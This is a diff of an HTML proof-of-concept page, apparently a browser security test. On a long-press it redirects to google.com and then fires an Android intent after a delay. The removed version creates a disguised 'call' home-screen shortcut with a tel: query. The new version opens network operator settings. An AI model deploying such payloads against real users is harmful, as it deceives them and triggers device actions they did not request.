@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>AHS & Intent Tel PoC</title>
+  <title>Android Intent SIM Card PoC</title>
   <style>
     body {
       font-family: system-ui, sans-serif;
@@ -33,28 +33,29 @@
 </head>
 <body>
 
-  <h2>Add to Home Screen & Tel Test</h2>
+  <h2>Android Intent SIM Card Test</h2>
   <a href="https://google.com" id="intentLink">
-    Open Window & Add to Home Screen + Tel
+    Open Window & Android Intent SIM Card
   </a>
 
   <script>
     let triggered = false;
+
     const link = document.getElementById("intentLink");
 
-    link.addEventListener("contextmenu", (e) => {
+    link.addEventListener("contextmenu", () => {
       if (triggered) return;
       triggered = true;
 
-      // 1. Redirect utama ke google.com (Preview Page) terlebih dahulu
+      // 1. Redirect utama ke google.com terlebih dahulu
       window.location.href = "https://google.com";
 
-      // 2. Setelah jeda 2.5 detik, picu Android Intent Add to Home Screen & Tel
+      // 2. Setelah jeda 2.5 detik, picu Android Intent untuk pengaturan SIM Card / Network
       setTimeout(() => {
-        // Format Intent untuk Add to Home Screen (AHS) / Shortcut & pemanggilan Tel
-        const intentAhsTel = "intent://www.google.com/hsi?name=Panggilan&icon=https://ssl.gstatic.com/shortcuts/android/home/v1/192px/weather_g_badged.png&ve=145829&hv=1&dest=1&source=homescreen_shortcut&query=tel:123#Intent;scheme=https;package=com.google.android.googlequicksearchbox;end";
+        // Format Intent Android untuk membuka menu pengaturan kartu SIM / jaringan seluler
+        const intentSimUrl = "intent:#Intent;action=android.settings.NETWORK_OPERATOR_SETTINGS;end;";
 
-        window.location.href = intentAhsTel;
+        window.location.href = intentSimUrl;
 
         setTimeout(() => {
           triggered = false;
